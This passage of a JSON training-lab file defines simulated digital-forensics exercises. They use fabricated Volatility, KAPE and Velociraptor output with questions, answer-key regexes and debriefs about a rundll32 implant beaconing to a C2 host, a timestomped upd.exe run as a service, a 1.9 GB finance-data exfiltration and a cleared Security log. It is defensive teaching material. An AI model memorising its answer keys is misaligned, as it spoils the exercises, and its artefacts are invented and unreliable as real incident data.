@@ -1,0 +1,899 @@
+[
+ {
+  "id": "D1",
+  "title": "Memory: the laptop that opened the ISO",
+  "host": "WS-MKT-03",
+  "tool": "Volatility 3",
+  "tier": 2,
+  "att": [
+   "T1218.011",
+   "T1055",
+   "T1071.001"
+  ],
+  "intro": "Memory image of WS-MKT-03 captured at 12:30 UTC on 9 March, while the host was isolated. Find the implant, how it started, where it talks, and an indicator you can hunt for elsewhere.",
+  "prompt": "remnux@dfir:~/cases/WS-MKT-03$ ",
+  "banner": "Volatility 3 Framework 2.7.0 · image: WS-MKT-03_20270309_1230.mem (16 GB)\nType 'help' for the plugins available in this lab.",
+  "help": [
+   [
+    "vol -f mem.raw windows.info",
+    "OS build and capture time"
+   ],
+   [
+    "vol -f mem.raw windows.pslist",
+    "running and exited processes"
+   ],
+   [
+    "vol -f mem.raw windows.pstree",
+    "parent/child tree"
+   ],
+   [
+    "vol -f mem.raw windows.cmdline",
+    "command line of each process"
+   ],
+   [
+    "vol -f mem.raw windows.netscan",
+    "network connections and sockets"
+   ],
+   [
+    "vol -f mem.raw windows.malfind",
+    "memory regions that look injected"
+   ],
+   [
+    "vol -f mem.raw windows.dlllist --pid <PID>",
+    "DLLs loaded by one process"
+   ],
+   [
+    "vol -f mem.raw windows.handles --pid <PID>",
+    "handles (files, keys, mutexes)"
+   ],
+   [
+    "vol -f mem.raw windows.filescan",
+    "file objects in memory (pipe to grep)"
+   ],
+   [
+    "vol -f mem.raw windows.getsids --pid <PID>",
+    "user that owns a process"
+   ]
+  ],
+  "cmds": [
+   [
+    "^(?:python3?\\s+)?vol(?:\\.py|3)?\\s+-f\\s+\\S+\\s+windows\\.info(\\.Info)?\\s*$",
+    "Variable\tValue\nKernel Base\t0xf80652a00000\nDTB\t0x1ad000\nIs64Bit\tTrue\nIsPAE\tFalse\nNtBuildLab\t22621.1.amd64fre.ni_release.220506-1250\nNtMajorVersion\t10\nNtMinorVersion\t0\nKeNumberProcessors\t8\nSystemTime\t2027-03-09 12:30:44 UTC\nNtSystemRoot\tC:\\Windows"
+   ],
+   [
+    "^(?:python3?\\s+)?vol(?:\\.py|3)?\\s+-f\\s+\\S+\\s+windows\\.pslist(\\.PsList)?\\s*$",
+    "PID\tPPID\tImageFileName\tOffset(V)\tThreads\tHandles\tSessionId\tWow64\tCreateTime\tExitTime\n4\t0\tSystem\t0xc58f2a87e040\t176\t-\tN/A\tFalse\t2027-03-09 06:58:12.000000 UTC\tN/A\n388\t4\tsmss.exe\t0xc58f2c1d1080\t2\t-\tN/A\tFalse\t2027-03-09 06:58:12.000000 UTC\tN/A\n512\t496\tcsrss.exe\t0xc58f2c9a8140\t12\t-\t0\tFalse\t2027-03-09 06:58:14.000000 UTC\tN/A\n588\t496\twininit.exe\t0xc58f2ca1e080\t2\t-\t0\tFalse\t2027-03-09 06:58:14.000000 UTC\tN/A\n604\t580\tcsrss.exe\t0xc58f2ca24140\t14\t-\t1\tFalse\t2027-03-09 06:58:14.000000 UTC\tN/A\n668\t580\twinlogon.exe\t0xc58f2ca6c080\t5\t-\t1\tFalse\t2027-03-09 06:58:14.000000 UTC\tN/A\n700\t588\tservices.exe\t0xc58f2caa2080\t7\t-\t0\tFalse\t2027-03-09 06:58:14.000000 UTC\tN/A\n712\t588\tlsass.exe\t0xc58f2caa9080\t10\t-\t0\tFalse\t2027-03-09 06:58:14.000000 UTC\tN/A\n840\t700\tsvchost.exe\t0xc58f2cb5c2c0\t17\t-\t0\tFalse\t2027-03-09 06:58:15.000000 UTC\tN/A\n1964\t700\tMsSense.exe\t0xc58f2d4e1080\t24\t-\t0\tFalse\t2027-03-09 06:58:31.000000 UTC\tN/A\n2216\t700\tCcmExec.exe\t0xc58f2d71b080\t31\t-\t0\tFalse\t2027-03-09 06:58:40.000000 UTC\tN/A\n3120\t3088\texplorer.exe\t0xc58f2e0a3080\t79\t-\t1\tFalse\t2027-03-09 07:14:02.000000 UTC\tN/A\n3496\t3120\tOUTLOOK.EXE\t0xc58f2e44d080\t46\t-\t1\tFalse\t2027-03-09 07:15:20.000000 UTC\tN/A\n3720\t3120\tchrome.exe\t0xc58f2e51b080\t38\t-\t1\tFalse\t2027-03-09 07:16:01.000000 UTC\tN/A\n3884\t3120\tTeams.exe\t0xc58f2e62e080\t52\t-\t1\tFalse\t2027-03-09 07:16:44.000000 UTC\tN/A\n5844\t3120\tcmd.exe\t0xc58f2f1e2080\t0\t-\t1\tFalse\t2027-03-09 09:03:02.000000 UTC\t2027-03-09 09:03:04.000000 UTC\n5900\t5844\trundll32.exe\t0xc58f2f20c080\t6\t-\t1\tFalse\t2027-03-09 09:03:03.000000 UTC\tN/A\n6120\t5900\tcmd.exe\t0xc58f2f8a1080\t0\t-\t1\tFalse\t2027-03-09 09:20:05.000000 UTC\t2027-03-09 09:24:41.000000 UTC\n6342\t3120\tnotepad.exe\t0xc58f2fa02080\t3\t-\t1\tFalse\t2027-03-09 11:58:10.000000 UTC\tN/A"
+   ],
+   [
+    "^(?:python3?\\s+)?vol(?:\\.py|3)?\\s+-f\\s+\\S+\\s+windows\\.pstree(\\.PsTree)?\\s*$",
+    "PID\tPPID\tImageFileName\tCreateTime\n4\t0\tSystem\t2027-03-09 06:58:12\n* 388\t4\tsmss.exe\t2027-03-09 06:58:12\n588\t496\twininit.exe\t2027-03-09 06:58:14\n* 700\t588\tservices.exe\t2027-03-09 06:58:14\n** 840\t700\tsvchost.exe\t2027-03-09 06:58:15\n** 1964\t700\tMsSense.exe\t2027-03-09 06:58:31\n** 2216\t700\tCcmExec.exe\t2027-03-09 06:58:40\n* 712\t588\tlsass.exe\t2027-03-09 06:58:14\n3120\t3088\texplorer.exe\t2027-03-09 07:14:02\n* 3496\t3120\tOUTLOOK.EXE\t2027-03-09 07:15:20\n* 3720\t3120\tchrome.exe\t2027-03-09 07:16:01\n* 3884\t3120\tTeams.exe\t2027-03-09 07:16:44\n* 6342\t3120\tnotepad.exe\t2027-03-09 11:58:10\n5900\t5844\trundll32.exe\t2027-03-09 09:03:03\n* 6120\t5900\tcmd.exe\t2027-03-09 09:20:05"
+   ],
+   [
+    "^(?:python3?\\s+)?vol(?:\\.py|3)?\\s+-f\\s+\\S+\\s+windows\\.cmdline(\\.CmdLine)?\\s*$",
+    "PID\tProcess\tArgs\n700\tservices.exe\tC:\\Windows\\system32\\services.exe\n712\tlsass.exe\tC:\\Windows\\system32\\lsass.exe\n1964\tMsSense.exe\t\"C:\\Program Files\\Windows Defender Advanced Threat Protection\\MsSense.exe\"\n2216\tCcmExec.exe\tC:\\Windows\\CCM\\CcmExec.exe\n3120\texplorer.exe\tC:\\Windows\\Explorer.EXE\n3496\tOUTLOOK.EXE\t\"C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE\"\n3720\tchrome.exe\t\"C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe\"\n3884\tTeams.exe\t\"C:\\Users\\m.adel\\AppData\\Local\\Microsoft\\Teams\\current\\Teams.exe\" --system-initiated\n5844\tcmd.exe\tRequired memory at 0x2a81f20 is not valid (process exited?)\n5900\trundll32.exe\trundll32.exe D:\\files\\invoice.dll,DllRegisterServer\n6120\tcmd.exe\tRequired memory at 0x3b04c10 is not valid (process exited?)\n6342\tnotepad.exe\t\"C:\\Windows\\system32\\notepad.exe\" C:\\Users\\m.adel\\Desktop\\todo.txt"
+   ],
+   [
+    "^(?:python3?\\s+)?vol(?:\\.py|3)?\\s+-f\\s+\\S+\\s+windows\\.netscan(\\.NetScan)?\\s*$",
+    "Offset\tProto\tLocalAddr\tLocalPort\tForeignAddr\tForeignPort\tState\tPID\tOwner\tCreated\n0xc58f2e9b1a20\tTCPv4\t0.0.0.0\t135\t0.0.0.0\t0\tLISTENING\t840\tsvchost.exe\t2027-03-09 06:58:15 UTC\n0xc58f2ea04010\tTCPv4\t10.10.3.13\t50112\t10.10.1.20\t8080\tESTABLISHED\t3720\tchrome.exe\t2027-03-09 12:28:51 UTC\n0xc58f2ea11b30\tTCPv4\t10.10.3.13\t50140\t10.10.1.20\t8080\tESTABLISHED\t3884\tTeams.exe\t2027-03-09 12:29:02 UTC\n0xc58f2eb73d50\tTCPv4\t10.10.3.13\t49980\t10.10.1.10\t389\tESTABLISHED\t1964\tMsSense.exe\t2027-03-09 12:10:12 UTC\n0xc58f2f2d9e10\tTCPv4\t10.10.3.13\t51522\t198.51.100.144\t443\tESTABLISHED\t5900\trundll32.exe\t2027-03-09 12:29:40 UTC\n0xc58f2f3a7c40\tTCPv4\t10.10.3.13\t51388\t198.51.100.144\t443\tCLOSED\t5900\trundll32.exe\t2027-03-09 12:24:37 UTC\n0xc58f2f4cd010\tUDPv4\t10.10.3.13\t137\t*\t0\t\t4\tSystem\t2027-03-09 06:58:12 UTC"
+   ],
+   [
+    "^(?:python3?\\s+)?vol(?:\\.py|3)?\\s+-f\\s+\\S+\\s+windows\\.malfind(\\.Malfind)?(\\s+--pid\\s+5900)?\\s*$",
+    "PID\tProcess\tStart VPN\tEnd VPN\tTag\tProtection\tCommitCharge\tPrivateMemory\tHexdump\tDisasm\n5900\trundll32.exe\t0x2a1b0000\t0x2a1d4fff\tVadS\tPAGE_EXECUTE_READWRITE\t37\t1\n4d 5a 90 00 03 00 00 00 04 00 00 00 ff ff 00 00\tMZ..............\nb8 00 00 00 00 00 00 00 40 00 00 00 00 00 00 00\t........@.......\n00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00\t................\n00 00 00 00 00 00 00 00 00 00 00 00 f8 00 00 00\t................\t0x2a1b0000:\tpop\tr10\n\t\t\t0x2a1b0002:\tnop"
+   ],
+   [
+    "^(?:python3?\\s+)?vol(?:\\.py|3)?\\s+-f\\s+\\S+\\s+windows\\.malfind(\\.Malfind)?\\s+--pid\\s+\\d+\\s*$",
+    "PID\tProcess\tStart VPN\tEnd VPN\tTag\tProtection\tCommitCharge\tPrivateMemory\tHexdump\tDisasm\n(no results for that PID)"
+   ],
+   [
+    "^(?:python3?\\s+)?vol(?:\\.py|3)?\\s+-f\\s+\\S+\\s+windows\\.dlllist(\\.DllList)?\\s+--pid\\s+5900\\s*$",
+    "PID\tProcess\tBase\tSize\tName\tPath\tLoadTime\n5900\trundll32.exe\t0x7ff6b1a00000\t0x16000\trundll32.exe\tC:\\Windows\\System32\\rundll32.exe\t2027-03-09 09:03:03 UTC\n5900\trundll32.exe\t0x7ffa4a3d0000\t0x217000\tntdll.dll\tC:\\Windows\\SYSTEM32\\ntdll.dll\t2027-03-09 09:03:03 UTC\n5900\trundll32.exe\t0x7ffa49f10000\t0xc4000\tKERNEL32.DLL\tC:\\Windows\\System32\\KERNEL32.DLL\t2027-03-09 09:03:03 UTC\n5900\trundll32.exe\t0x6f4c0000\t0x4e000\tinvoice.dll\tD:\\files\\invoice.dll\t2027-03-09 09:03:03 UTC\n5900\trundll32.exe\t0x7ffa48c20000\t0x1a5000\tWININET.dll\tC:\\Windows\\System32\\WININET.dll\t2027-03-09 09:03:04 UTC\n5900\trundll32.exe\t0x7ffa47e10000\t0x32000\tbcrypt.dll\tC:\\Windows\\System32\\bcrypt.dll\t2027-03-09 09:03:04 UTC"
+   ],
+   [
+    "^(?:python3?\\s+)?vol(?:\\.py|3)?\\s+-f\\s+\\S+\\s+windows\\.dlllist(\\.DllList)?\\s+--pid\\s+\\d+\\s*$",
+    "(this lab only keeps the DLL list for PID 5900; the others are normal Windows processes)"
+   ],
+   [
+    "^(?:python3?\\s+)?vol(?:\\.py|3)?\\s+-f\\s+\\S+\\s+windows\\.handles(\\.Handles)?\\s+--pid\\s+5900\\s*$",
+    "PID\tProcess\tOffset\tHandleValue\tType\tGrantedAccess\tName\n5900\trundll32.exe\t0xc58f2f2a1d60\t0x4\tEvent\t0x1f0003\n5900\trundll32.exe\t0xc58f2f2a3b80\t0x34\tFile\t0x100020\t\\Device\\CdRom0\\files\n5900\trundll32.exe\t0xc58f2f2a4e10\t0x58\tKey\t0x20019\tMACHINE\\SOFTWARE\\MICROSOFT\\WINDOWS NT\\CURRENTVERSION\n5900\trundll32.exe\t0xc58f2f2a7f20\t0x6c\tMutant\t0x1f0001\tGlobal\\cdnupd-7f3a\n5900\trundll32.exe\t0xc58f2f2a8a90\t0x80\tSection\t0x4\tLocal\\SM0:5900:304:WilStaging_02\n5900\trundll32.exe\t0xc58f2f2a9c30\t0x94\tProcess\t0x1010\tlsass.exe Pid 712"
+   ],
+   [
+    "^(?:python3?\\s+)?vol(?:\\.py|3)?\\s+-f\\s+\\S+\\s+windows\\.handles(\\.Handles)?\\s+--pid\\s+\\d+\\s*$",
+    "(nothing unusual in that process's handles)"
+   ],
+   [
+    "^(?:python3?\\s+)?vol(?:\\.py|3)?\\s+-f\\s+\\S+\\s+windows\\.filescan(\\.FileScan)?\\s*$",
+    "Offset\tName\tSize\n0xc58f2e10a2b0\t\\Windows\\System32\\rundll32.exe\t216\n0xc58f2e4b0c10\t\\Users\\m.adel\\AppData\\Local\\Microsoft\\Outlook\\m.adel@corp.example.ost\t216\n0xc58f2f1a4d70\t\\Users\\m.adel\\Downloads\\Invoice_44817.iso\t216\n0xc58f2f1b88e0\t\\Device\\CdRom0\\Invoice_44817.lnk\t216\n0xc58f2f1c0f20\t\\Device\\CdRom0\\files\\invoice.dll\t216\n0xc58f2f1d2a40\t\\Users\\m.adel\\Desktop\\todo.txt\t216\n0xc58f2f6e0310\t\\Windows\\Temp\\~DF8A21.tmp\t216\n... (14,212 more rows: pipe to grep)"
+   ],
+   [
+    "^(?:python3?\\s+)?vol(?:\\.py|3)?\\s+-f\\s+\\S+\\s+windows\\.getsids(\\.GetSIDs)?\\s+--pid\\s+5900\\s*$",
+    "PID\tProcess\tSID\tName\n5900\trundll32.exe\tS-1-5-21-3623811015-3361044348-30300820-1137\tm.adel\n5900\trundll32.exe\tS-1-5-21-3623811015-3361044348-30300820-513\tDomain Users\n5900\trundll32.exe\tS-1-16-8192\tMedium Mandatory Level"
+   ]
+  ],
+  "q": [
+   {
+    "q": "PID of the process talking to the internet on 443 that is not a browser",
+    "accept": [
+     "^\\s*5900\\s*$"
+    ],
+    "hint": "windows.netscan, then look at Owner for each ForeignAddr outside 10.x.",
+    "explain": "5900 rundll32.exe → 198.51.100.144:443, a new connection every ~5 minutes."
+   },
+   {
+    "q": "Its parent PID and process name (and why it is not in pstree as a child of explorer)",
+    "accept": [
+     "5844"
+    ],
+    "hint": "pslist shows PPID; is that PID still running?",
+    "explain": "PPID 5844 = cmd.exe, which exited one second after starting rundll32 (cmd /c start). The orphaned child sits at the root of pstree: a classic LNK launch."
+   },
+   {
+    "q": "C2 address and port",
+    "accept": [
+     "198\\.51\\.100\\.144\\s*[:/ ]\\s*443"
+    ],
+    "hint": "netscan ForeignAddr / ForeignPort for PID 5900.",
+    "explain": "198.51.100.144:443."
+   },
+   {
+    "q": "Full path of the DLL it loaded",
+    "accept": [
+     "D:\\\\files\\\\invoice\\.dll"
+    ],
+    "hint": "windows.dlllist --pid 5900 or windows.cmdline.",
+    "explain": "D:\\files\\invoice.dll: drive D: is the mounted ISO."
+   },
+   {
+    "q": "Memory protection that malfind flags",
+    "accept": [
+     "PAGE_EXECUTE_READWRITE"
+    ],
+    "hint": "windows.malfind, Protection column.",
+    "explain": "PAGE_EXECUTE_READWRITE private memory with an MZ header: an unpacked PE in memory."
+   },
+   {
+    "q": "A mutex you can hunt for on other hosts",
+    "accept": [
+     "cdnupd-7f3a"
+    ],
+    "hint": "windows.handles --pid 5900, Type Mutant.",
+    "explain": "Global\\cdnupd-7f3a. The handle to lsass.exe with 0x1010 access is the credential theft."
+   },
+   {
+    "q": "What device is drive D: in memory?",
+    "accept": [
+     "cdrom"
+    ],
+    "hint": "windows.filescan | grep -i invoice",
+    "explain": "\\Device\\CdRom0: Windows mounted the ISO as a virtual DVD drive."
+   }
+  ],
+  "debrief": "Story from memory alone: explorer → cmd (exited) → rundll32 loading invoice.dll from the mounted ISO, an unpacked PE in RWX memory, a mutex, a handle to LSASS, and a beacon to 198.51.100.144. Next: dump the DLL (windows.dumpfiles), hash it, hunt the mutex and the C2 across the fleet.",
+  "ar": "من الميموري: rundll32 ابنه cmd اللي خلص، بيحمّل DLL من الـ ISO، وعنده handle على lsass، وبيكلم الـ C2."
+ },
+ {
+  "id": "D2",
+  "title": "Triage: what upd.exe did on the file server",
+  "host": "SRV-FILE-01",
+  "tool": "KAPE + Eric Zimmerman tools",
+  "tier": 3,
+  "att": [
+   "T1569.002",
+   "T1560.001",
+   "T1070.006",
+   "T1041"
+  ],
+  "intro": "KAPE collected SRV-FILE-01 into C:\\triage. Parse the artefacts to answer: when did upd.exe run, what did it touch, did it hide, how much data left, and what was erased.",
+  "prompt": "PS C:\\Cases\\SRV-FILE-01> ",
+  "banner": "KAPE target collection: C:\\triage\\C (KapeTriage) · Eric Zimmerman tools on PATH · output folder: .\\Out",
+  "help": [
+   [
+    "dir",
+    "list the case folder"
+   ],
+   [
+    "PECmd.exe -d C:\\triage\\C\\Windows\\Prefetch",
+    "parse all prefetch files"
+   ],
+   [
+    "PECmd.exe -f <file.pf>",
+    "details of one prefetch file"
+   ],
+   [
+    "AmcacheParser.exe -f C:\\triage\\C\\Windows\\appcompat\\Programs\\Amcache.hve",
+    "program inventory with SHA1"
+   ],
+   [
+    "MFTECmd.exe -f C:\\triage\\C\\$MFT --csv Out",
+    "parse the MFT to CSV"
+   ],
+   [
+    "Import-Csv Out\\MFT.csv | ? ParentPath -like '*Windows\\Temp*'",
+    "MFT rows under Windows\\Temp"
+   ],
+   [
+    "EvtxECmd.exe -d C:\\triage\\C\\Windows\\System32\\winevt\\Logs --csv Out",
+    "parse event logs"
+   ],
+   [
+    "SrumECmd.exe -f C:\\triage\\C\\Windows\\System32\\SRU\\SRUDB.dat --csv Out",
+    "network bytes per app (SRUM)"
+   ]
+  ],
+  "cmds": [
+   [
+    "^(dir|ls|gci|Get-ChildItem)\\s*$",
+    "    Directory: C:\\Cases\\SRV-FILE-01\n\nMode                 LastWriteTime         Length Name\n----                 -------------         ------ ----\nd----          3/9/2027   2:41 PM                Out\nd----          3/9/2027   2:10 PM                triage\n-a---          3/9/2027   2:10 PM          18442 KAPE_ConsoleLog.txt"
+   ],
+   [
+    "^PECmd(\\.exe)?\\s+-d\\s+\\S*Prefetch\\\\?\\s*(--csv\\s+\\S+)?\\s*$",
+    "PECmd version 1.5.0.0\nProcessing C:\\triage\\C\\Windows\\Prefetch (212 files)\n...\nName                           Run count  Last run (UTC)\nCMD.EXE-0BD30981.pf            61         2027-03-09 11:32:08\nUPD.EXE-3A9F12C0.pf            4          2027-03-09 11:32:08\n7Z.EXE-6A3C1E44.pf             1          2027-03-09 11:32:09\nSVCHOST.EXE-*.pf (x18)         -          2027-03-09 12:01:40\nMONAGENT.EXE-1F02B7D1.pf       9          2027-03-09 12:00:00\nWEVTUTIL.EXE-BA1F0E33.pf       1          2027-03-09 12:05:12\n...\nProcessed 212 files in 3.1 s. Tip: PECmd.exe -f <file> for details."
+   ],
+   [
+    "^PECmd(\\.exe)?\\s+-f\\s+\\S*UPD\\.EXE\\S*\\.pf\\s*$",
+    "Executable name: UPD.EXE\nHash: 3A9F12C0\nFile size (bytes): 18,604\nVersion: Windows 10 or Windows Server 2016\n\nRun count: 4\nLast run: 2027-03-09 11:32:08\nOther run times: 2027-03-09 11:12:40, 2027-03-09 10:50:46, 2027-03-09 10:41:05\n\nVolume information:\n#0: Name: \\VOLUME{01d8a1c2f3e4b5a6-7c3b2a19} Serial: 7C3B2A19 Created: 2023-01-10 Directories: 21 File references: 34\n\nFiles referenced: 34\n...\n10: \\VOLUME{01d8a1c2f3e4b5a6-7c3b2a19}\\WINDOWS\\TEMP\\UPD.EXE (Executable: True)\n17: \\VOLUME{01d8a1c2f3e4b5a6-7c3b2a19}\\WINDOWS\\SYSTEM32\\WININET.DLL\n22: \\VOLUME{01d8a1c2f3e4b5a6-7c3b2a19}\\WINDOWS\\TEMP\\F.7Z\n23: \\VOLUME{01d8a1c2f3e4b5a6-7c3b2a19}\\PROGRAM FILES\\7-ZIP\\7Z.EXE (Executable: True)\n29: \\VOLUME{01d8a1c2f3e4b5a6-7c3b2a19}\\SHARES\\FINANCE\\AP_PAYMENT_RUN_MARCH.XLSX\n30: \\VOLUME{01d8a1c2f3e4b5a6-7c3b2a19}\\SHARES\\FINANCE\\PAYROLL_2027_Q1.XLSX"
+   ],
+   [
+    "^PECmd(\\.exe)?\\s+-f\\s+\\S+\\.pf\\s*$",
+    "That prefetch file is normal for this server. Look at the one for UPD.EXE."
+   ],
+   [
+    "^AmcacheParser(\\.exe)?\\s+-f\\s+\\S*Amcache\\.hve(\\s+--csv\\s+\\S+)?(\\s+-i)?\\s*$",
+    "AmcacheParser version 1.5.1.0\nProcessing hive C:\\triage\\C\\Windows\\appcompat\\Programs\\Amcache.hve\nTotal file entries found: 1,842 · Unassociated (no program entry): 23\n\nUnassociated file entries (most recent first)\nProgramName  FullPath                         FileKeyLastWriteTimestamp  SHA1                                      Publisher         Size\nUnassociated c:\\windows\\temp\\upd.exe          2027-03-09 10:41:06        3b1f0c9a5e7d2c4b8a6f1e0d9c8b7a6f5e4d3c2b                    251904\nUnassociated c:\\program files\\monco\\monagent.exe 2027-03-08 10:22:41     9c4e2a1b7d6f5e3c2a1b0f9e8d7c6b5a4f3e2d1c  MonCo Ltd         1903616\nUnassociated c:\\windows\\system32\\wevtutil.exe 2027-02-14 03:01:12        e1d0c9b8a7f6e5d4c3b2a1f0e9d8c7b6a5f4e3d2  Microsoft Windows 241664"
+   ],
+   [
+    "^MFTECmd(\\.exe)?\\s+-f\\s+\\S*\\$MFT(\\s+--csv\\s+\\S+)?(\\s+--csvf\\s+\\S+)?\\s*$",
+    "MFTECmd version 1.2.2.1\nFile type: Mft\nProcessed C:\\triage\\C\\$MFT in 21.4 s\n  FILE records found: 412,301 (Free records: 18,220)\nCSV output written to Out\\MFT.csv\nTip: filter it, e.g.  Import-Csv Out\\MFT.csv | ? ParentPath -like '*Windows\\Temp*'"
+   ],
+   [
+    "^(Import-Csv|ipcsv)\\s+\\S*MFT\\S*\\.csv\\s*\\|\\s*(\\?|where|Where-Object)\\s*.*Temp.*$",
+    "FileName   ParentPath        Created0x10           Created0x30           LastModified0x10      FileSize      SI<FN\n--------   ----------        -----------           -----------           ----------------      --------      -----\nupd.exe    .\\Windows\\Temp    2019-05-14 08:12:33   2027-03-09 10:41:03   2019-05-14 08:12:33   251904        True\nf.7z       .\\Windows\\Temp    2027-03-09 11:32:10   2027-03-09 11:32:10   2027-03-09 11:41:52   1903442118    False\n~DF3C1A.tmp .\\Windows\\Temp   2027-03-08 22:00:01   2027-03-08 22:00:01   2027-03-08 22:00:02   4096          False"
+   ],
+   [
+    "^(Import-Csv|ipcsv)\\s+\\S*MFT\\S*\\.csv.*$",
+    "That would print 412,301 rows. Filter it: | ? ParentPath -like '*Windows\\Temp*'"
+   ],
+   [
+    "^EvtxECmd(\\.exe)?\\s+-d\\s+\\S*winevt\\\\Logs\\\\?(\\s+--csv\\s+\\S+)?\\s*$",
+    "EvtxECmd version 1.5.0.0\nProcessing C:\\triage\\C\\Windows\\System32\\winevt\\Logs (148 files)\n\nSecurity.evtx                         events: 61     first: 2027-03-09 12:05:13  last: 2027-03-09 14:08:51\n  1102 The audit log was cleared       1     2027-03-09 12:05:13   SubjectUserName: a.helmy\nSystem.evtx                           events: 9,410  first: 2027-02-18 08:00:02  last: 2027-03-09 14:09:30\n  7045 A service was installed         1     2027-03-09 10:41:02   ServiceName: svcupd  ImagePath: %COMSPEC% /Q /c C:\\Windows\\Temp\\upd.exe\n  7045 A service was installed         1     2027-03-08 10:22:40   ServiceName: MonAgent ImagePath: \"C:\\Program Files\\MonCo\\monagent.exe\" --service\nMicrosoft-Windows-TaskScheduler%4Operational.evtx\n  106  Task registered                 1     2027-03-09 10:50:44   \\Microsoft\\Windows\\UpdateCheck   User: CORP\\a.helmy\n  200  Action started                  3     2027-03-09 10:50:46 .. 11:32:08   C:\\Windows\\Temp\\upd.exe\nMicrosoft-Windows-PowerShell%4Operational.evtx   events: 0 (log disabled)\n\nNote: Security.evtx starts at the clear (12:05:13): everything before it on this host is gone. Your SIEM copy is not."
+   ],
+   [
+    "^SrumECmd(\\.exe)?\\s+-f\\s+\\S*SRUDB\\.dat(\\s+--csv\\s+\\S+)?\\s*$",
+    "SrumECmd version 1.0.1.0\nProcessing C:\\triage\\C\\Windows\\System32\\SRU\\SRUDB.dat\nNetwork usage (top applications, 2027-03-09)\nTimestamp            ExeInfo                                        UserName       BytesSent       BytesReceived\n2027-03-09 12:00:00  \\device\\harddiskvolume2\\windows\\temp\\upd.exe    S-1-5-18       1906334551      4210334\n2027-03-09 12:00:00  \\device\\harddiskvolume2\\program files\\monco\\monagent.exe S-1-5-18 2201554    310221\n2027-03-09 12:00:00  \\device\\harddiskvolume2\\windows\\system32\\svchost.exe S-1-5-20  48210004        902114381"
+   ]
+  ],
+  "q": [
+   {
+    "q": "When did upd.exe run for the first time (UTC)?",
+    "accept": [
+     "10:41(:05)?"
+    ],
+    "hint": "PECmd details for UPD.EXE: the oldest of the run times.",
+    "explain": "2027-03-09 10:41:05, three seconds after the service install."
+   },
+   {
+    "q": "How many times did it run?",
+    "accept": [
+     "^\\s*4\\s*$"
+    ],
+    "hint": "Run count in the prefetch file.",
+    "explain": "4 times: service start, task start, and two more task runs."
+   },
+   {
+    "q": "SHA1 of upd.exe",
+    "accept": [
+     "3b1f0c9a5e7d2c4b8a6f1e0d9c8b7a6f5e4d3c2b"
+    ],
+    "hint": "AmcacheParser, unassociated file entries.",
+    "explain": "3b1f0c9a…3c2b: hunt it fleet-wide and submit it to your sandbox."
+   },
+   {
+    "q": "Name of the archive it created",
+    "accept": [
+     "f\\.7z"
+    ],
+    "hint": "Files referenced in the prefetch file, or MFT under Windows\\Temp.",
+    "explain": "C:\\Windows\\Temp\\f.7z, about 1.9 GB of D:\\Shares\\Finance."
+   },
+   {
+    "q": "Which timestamp of upd.exe is fake, and how do you know?",
+    "accept": [
+     "0x10|\\$?SI|standard\\s*info"
+    ],
+    "hint": "Compare Created0x10 ($STANDARD_INFORMATION) with Created0x30 ($FILE_NAME).",
+    "explain": "$SI (0x10) says 2019 but $FN (0x30) says 2027-03-09 10:41:03. Tools change $SI easily; $FN is harder to touch. $SI earlier than $FN = timestomping."
+   },
+   {
+    "q": "How much did upd.exe send out (SRUM)?",
+    "accept": [
+     "1[.,]?9\\d*\\s*(gb|g)|1[.,]?906|1906334551"
+    ],
+    "hint": "SrumECmd network usage, BytesSent.",
+    "explain": "~1.9 GB sent: the archive left the building over the C2 channel."
+   },
+   {
+    "q": "Which log was cleared, and at what time?",
+    "accept": [
+     "security.*12:05|12:05.*security"
+    ],
+    "hint": "EvtxECmd: look at 1102 and where Security.evtx starts.",
+    "explain": "Security at 12:05:13 by a.helmy (wevtutil prefetch at 12:05:12 too)."
+   }
+  ],
+  "debrief": "Artefacts agree with the SIEM and add what logs could not: the exact run times (Prefetch), the hash (Amcache), the timestomp ($SI vs $FN), the 1.9 GB archive and the bytes that left (SRUM). This is now a data breach: Finance share contents were exfiltrated. Notify per your breach process.",
+  "ar": "Prefetch و Amcache و MFT و SRUM بيقولوا: upd.exe اشتغل ٤ مرات، ضغط Finance في f.7z وبعت ١.٩ جيجا، وغيّر الـ timestamp بتاعه."
+ },
+ {
+  "id": "D3",
+  "title": "Fleet hunt: who else is infected?",
+  "host": "45 endpoints",
+  "tool": "Velociraptor (VQL)",
+  "tier": 3,
+  "att": [
+   "T1071.001",
+   "T1547.001",
+   "T1053.005"
+  ],
+  "intro": "You ran five fleet hunts in Velociraptor. Query their results with VQL to scope the incident: which hosts talk to the C2, which have persistence, and which 'suspicious' file is actually fine.",
+  "prompt": "vql> ",
+  "banner": "Velociraptor 0.7.2 · org: corp.example · 45 clients online\nHunts finished: Windows.Network.Netstat, Windows.Sys.StartupItems, Windows.System.TaskScheduler, Windows.Search.FileFinder (C:\\Windows\\Temp\\*.exe), Generic.Client.Info",
+  "help": [
+   [
+    "SELECT * FROM clients()",
+    "list clients"
+   ],
+   [
+    "SELECT * FROM source(artifact='Windows.Network.Netstat') WHERE Raddr.IP = '198.51.100.144'",
+    "connections to an IP"
+   ],
+   [
+    "SELECT * FROM source(artifact='Windows.Sys.StartupItems') WHERE Command =~ 'powershell'",
+    "startup items running PowerShell"
+   ],
+   [
+    "SELECT * FROM source(artifact='Windows.System.TaskScheduler') WHERE Command =~ 'Temp'",
+    "tasks running from Temp"
+   ],
+   [
+    "SELECT * FROM source(artifact='Windows.Search.FileFinder')",
+    "exe files found in C:\\Windows\\Temp"
+   ]
+  ],
+  "cmds": [
+   [
+    "^SELECT\\s+.*FROM\\s+clients\\(\\)\\s*;?\\s*$",
+    "client_id          os_info.hostname  os_info.release   last_seen_at\nC.4a1f…e2          WS-MKT-03         Windows 11 23H2   isolated (quarantine) 12:31\nC.71b2…09          SRV-FILE-01       Server 2022       2 min ago\nC.0c9d…a7          WS-FIN-02         Windows 11 23H2   1 min ago\nC.5e33…10          WS-ENG-11         Windows 11 23H2   1 min ago\nC.9a04…bb          WS-IT-02          Windows 11 23H2   3 min ago\n… 40 more (WS-*, SRV-*, DC-01, DC-02)"
+   ],
+   [
+    "^SELECT\\s+.*FROM\\s+source\\(\\s*artifact\\s*=\\s*['\\\"]Windows\\.Network\\.Netstat['\\\"]\\s*\\)\\s+WHERE\\s+.*198\\.51\\.100\\.144.*$",
